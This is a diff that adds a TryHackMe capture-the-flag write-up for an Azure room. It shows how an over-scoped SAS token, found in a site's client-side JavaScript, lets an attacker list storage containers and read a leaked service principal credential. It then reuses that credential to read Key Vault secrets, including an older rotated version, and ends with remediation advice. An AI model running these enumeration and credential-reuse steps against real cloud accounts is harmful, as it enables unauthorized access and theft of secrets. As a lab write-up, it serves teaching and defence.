@@ -1,0 +1,244 @@
+# CryptoCabana — TryHackMe Writeup
+
+**Difficulty:** Medium
+**Category:** Cloud Security → Azure → SAS Token Misconfiguration → Credential Leakage → Key Vault Secret Versioning
+
+## Overview
+
+CryptoCabana is a themed Azure challenge built around a fake "seed phrase
+backup kiosk" hosted as an Azure Static Website. A client-side SAS token —
+scoped far more broadly than the feature it supports actually needed —
+allowed enumeration of the entire storage account, exposing a hidden
+container with a leaked service principal credential. That credential
+unlocked an Azure Key Vault, where the final flag was split across three
+secret "shards" — one of which required checking secret **version
+history** rather than the current value, since it had been rotated after
+being flagged by "IT."
+
+**Flag:** `THM{n0t_ur_k3ys_n0t_ur_c01ns!}`
+
+---
+
+## 1. Recon — The Kiosk Site
+
+The target was an Azure Blob Storage static website:
+
+```
+https://cryptocabanaf5scjagc.z13.web.core.windows.net/
+```
+
+```bash
+curl -s https://cryptocabanaf5scjagc.z13.web.core.windows.net/
+```
+
+The page was a "seed phrase backup" form that PUTs the entered phrase
+directly to Azure Blob Storage from the browser, via `app.js`:
+
+```bash
+curl -s https://cryptocabanaf5scjagc.z13.web.core.windows.net/app.js
+```
+
+```js
+const STORAGE_ACCOUNT = "cryptocabanaf5scjagc";
+const BACKUPS_CONTAINER = "backups";
+const BACKUP_SAS = "?sv=2022-11-02&ss=b&srt=sco&sp=rl&se=2099-12-31T23:59:59Z&st=2024-01-01T00:00:00Z&spr=https&sig=...";
+
+function backupPhrase() {
+  const url = `https://${STORAGE_ACCOUNT}.blob.core.windows.net/${BACKUPS_CONTAINER}/${blobName}?${BACKUP_SAS}`;
+  fetch(url, { method: "PUT", headers: { "x-ms-blob-type": "BlockBlob" }, body: phrase });
+}
+```
+
+A hardcoded SAS token, shipped to every visitor's browser — required for
+the upload feature to work client-side, but worth scrutinizing closely.
+
+---
+
+## 2. The Over-Scoped SAS Token
+
+Breaking down the SAS token's query parameters:
+
+| Param | Value | Meaning |
+|---|---|---|
+| `ss` | `b` | Blob service |
+| `srt` | `sco` | **S**ervice, **C**ontainer, **O**bject — all three resource levels |
+| `sp` | `rl` | Read + List |
+| `se` | `2099-12-31...` | Expires effectively never |
+
+The feature only needed **write** access to one blob path in one
+container (`backups/<new-file>.txt`). Instead, the token was scoped with
+`srt=sco` and `sp=rl` — granting **read and list access across the entire
+storage account**, including containers never referenced anywhere on the
+site.
+
+### Enumerating the storage account
+
+```bash
+curl -s "https://cryptocabanaf5scjagc.blob.core.windows.net/?comp=list&sv=2022-11-02&ss=b&srt=sco&sp=rl&se=2099-12-31T23:59:59Z&st=2024-01-01T00:00:00Z&spr=https&sig=..."
+```
+
+```xml
+<Containers>
+  <Container><Name>$web</Name></Container>
+  <Container><Name>backups</Name></Container>
+  <Container><Name>vault</Name></Container>
+</Containers>
+```
+
+`vault` — never linked anywhere on the kiosk page — was exposed purely
+because the SAS token's scope was broader than the feature required.
+
+### Listing the hidden container
+
+```bash
+curl -s "https://cryptocabanaf5scjagc.blob.core.windows.net/vault?restype=container&comp=list&sv=2022-11-02&ss=b&srt=sco&sp=rl&se=2099-12-31T23:59:59Z&st=2024-01-01T00:00:00Z&spr=https&sig=..."
+```
+
+```xml
+<Blobs>
+  <Blob><Name>backup-service-account.json</Name></Blob>
+  <Blob><Name>seed_phrase.txt</Name></Blob>
+</Blobs>
+```
+
+---
+
+## 3. Leaked Service Principal Credentials
+
+```bash
+curl -s "https://cryptocabanaf5scjagc.blob.core.windows.net/vault/backup-service-account.json?sv=2022-11-02&ss=b&srt=sco&sp=rl&se=2099-12-31T23:59:59Z&st=2024-01-01T00:00:00Z&spr=https&sig=..."
+```
+
+```json
+{
+  "client_id": "dbcf2923-e4eb-4b72-a0a4-688aa1185cf5",
+  "client_secret": "<redacted>",
+  "key_vault_name": "ccabana-kv-f5scjagc",
+  "key_vault_uri": "https://ccabana-kv-f5scjagc.vault.azure.net/",
+  "note": "CryptoCabana backup automation account. Rotate this if it ever leaves the vault. -- IT",
+  "tenant_id": "8f8c5f8e-42d3-4ceb-97ad-241bbf446d6c"
+}
+```
+
+A full Azure service principal — client ID, secret, and tenant ID — plus
+the exact Key Vault it was meant to access, all sitting in a container
+that a "read-only" client-side SAS token was never supposed to reach.
+
+---
+
+## 4. Pivoting into Key Vault
+
+```bash
+az login --service-principal \
+  --username "<client_id>" \
+  --password "<client_secret>" \
+  --tenant "<tenant_id>"
+```
+
+```bash
+az keyvault secret list --vault-name ccabana-kv-f5scjagc --output table
+```
+
+```
+Name         Expires
+-----------  -------------------------
+key-shard-1
+key-shard-2
+key-shard-3
+master-key   2020-01-01T00:00:00+00:00
+```
+
+Four secrets. `master-key` had already expired years ago — a strong hint
+that the *current* values aren't the point; something in the history is.
+
+### Reading the shards
+
+```bash
+az keyvault secret show --vault-name ccabana-kv-f5scjagc --name key-shard-1 --query value -o tsv
+# THM{n0t_ur
+
+az keyvault secret show --vault-name ccabana-kv-f5scjagc --name key-shard-3 --query value -o tsv
+# ur_c01ns!}
+
+az keyvault secret show --vault-name ccabana-kv-f5scjagc --name key-shard-2 --query value -o tsv
+# "Rotated this after IT flagged it -- old value should still be
+#  recoverable if you know where to look."
+```
+
+`key-shard-2`'s **current** value wasn't flag content at all — it was a
+note pointing at Key Vault's secret versioning. Fetching `master-key`
+directly failed with a `403 Forbidden` (the service principal's role
+didn't permit reading it), confirming the current values were a dead end
+and the real path was through history.
+
+### Recovering the rotated-out version
+
+```bash
+az keyvault secret list-versions --vault-name ccabana-kv-f5scjagc --name key-shard-2 -o json
+```
+
+Two versions existed, created two seconds apart — the newer one (the
+note) had overwritten an older one:
+
+```bash
+az keyvault secret show --vault-name ccabana-kv-f5scjagc \
+  --name key-shard-2 \
+  --version <older-version-id> \
+  --query value -o tsv
+# _k3ys_n0t_
+```
+
+---
+
+## 5. Assembling the Flag
+
+| Shard | Value |
+|---|---|
+| `key-shard-1` | `THM{n0t_ur` |
+| `key-shard-2` (older version) | `_k3ys_n0t_` |
+| `key-shard-3` | `ur_c01ns!}` |
+
+```
+THM{n0t_ur_k3ys_n0t_ur_c01ns!}
+```
+
+---
+
+## Attack Chain Summary
+
+| Step | Technique | Result |
+|---|---|---|
+| 1 | Read client-side `app.js` on the static site | Found a hardcoded Storage SAS token |
+| 2 | Analyzed SAS token scope (`srt=sco`, `sp=rl`) | Token was over-privileged: account-wide read/list, not just the one blob path |
+| 3 | `?comp=list` at the storage account root | Found a `vault` container never linked from the site |
+| 4 | Listed and read blobs in `vault` | Found a leaked Azure service principal (`backup-service-account.json`) |
+| 5 | `az login --service-principal` | Authenticated as the leaked identity |
+| 6 | `az keyvault secret list` | Found `key-shard-1/2/3` and an expired `master-key` |
+| 7 | Checked `key-shard-2` version history | Recovered the real middle shard from an older, rotated-out version |
+| 8 | — | **Flag**: assembled from all three shards |
+
+## Root Causes / Remediation
+
+- **Over-scoped SAS token:** SAS tokens should follow least privilege —
+  scope to the exact resource (`srt=o`, not `srt=sco`) and exact
+  permission (`sp=c` for create/write only) actually required by the
+  client-side feature. A public-facing upload widget should never be able
+  to enumerate or read other containers in the same account.
+- **Secrets stored in Blob Storage instead of Key Vault:** the
+  `backup-service-account.json` file — a live credential — should never
+  have lived in a blob container reachable by a broadly-scoped SAS token.
+  Credentials belong in Key Vault (or a secrets manager) with tightly
+  scoped access policies, not alongside static site assets.
+- **Rotated secrets left recoverable via version history:** Key Vault
+  retains prior versions by default. If a secret is rotated because it
+  was compromised, the *old* version should be explicitly disabled or
+  purged — otherwise an attacker with `list`/`get` access can simply read
+  the version history and recover the "rotated-out" value anyway.
+- **Least-privilege RBAC on the service principal:** the leaked identity
+  was still blocked from reading the expired `master-key`, showing some
+  scoping was in place — but it should not have had `list`/`get` rights
+  over unrelated shard secrets it had no operational need to access
+  either.
+
+---
+
